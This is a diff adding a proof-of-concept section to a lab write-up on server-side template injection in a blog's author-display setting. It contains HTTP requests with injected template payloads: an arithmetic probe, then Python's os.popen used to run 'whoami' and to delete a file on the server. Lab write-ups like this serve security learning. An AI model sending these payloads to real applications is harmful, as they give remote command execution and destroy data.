@@ -17,6 +17,63 @@ By injecting Python code and template escape brackets, the attacker can execute 
 7. Verify that the file morale.txt is deleted.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+It is possible to update the email and set a preferred name:
+
+
+
+
+
+![img](images/Lab_08_SSTI_Code_Context/2.png)
+![img](images/Lab_08_SSTI_Code_Context/3.png)
+
+
+If you change it to the nickname, in the comments you see H0td0g:
+
+
+
+![img](images/Lab_08_SSTI_Code_Context/4.png)
+
+
+```
+POST /my-account/change-blog-post-author-display HTTP/2
+...
+
+blog-post-author-display=user.nickname}}{{2*2}}&csrf=PdLe58H5wvdQEv1PtPmQOJMvRz3krZgs
+```
+
+
+
+
+
+![img](images/Lab_08_SSTI_Code_Context/5.png)
+![img](images/Lab_08_SSTI_Code_Context/6.png)
+
+
+```
+POST /my-account/change-blog-post-author-display HTTP/2
+...
+
+blog-post-author-display=user.nickname}}{%+import+os+%}{{os.popen("whoami").read()}}&csrf=PdLe58H5wvdQEv1PtPmQOJMvRz3krZgs
+```
+
+
+
+
+
+![img](images/Lab_08_SSTI_Code_Context/7.png)
+![img](images/Lab_08_SSTI_Code_Context/8.png)
+
+
+``` 
+POST /my-account/change-blog-post-author-display HTTP/2
+...
+
+blog-post-author-display=user.nickname}}{%+import+os+%}{{os.popen("rm+/home/carlos/morale.txt").read()}}&csrf=PdLe58H5wvdQEv1PtPmQOJMvRz3krZgs
+```
+
+
+
+![img](images/Lab_08_SSTI_Code_Context/9.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
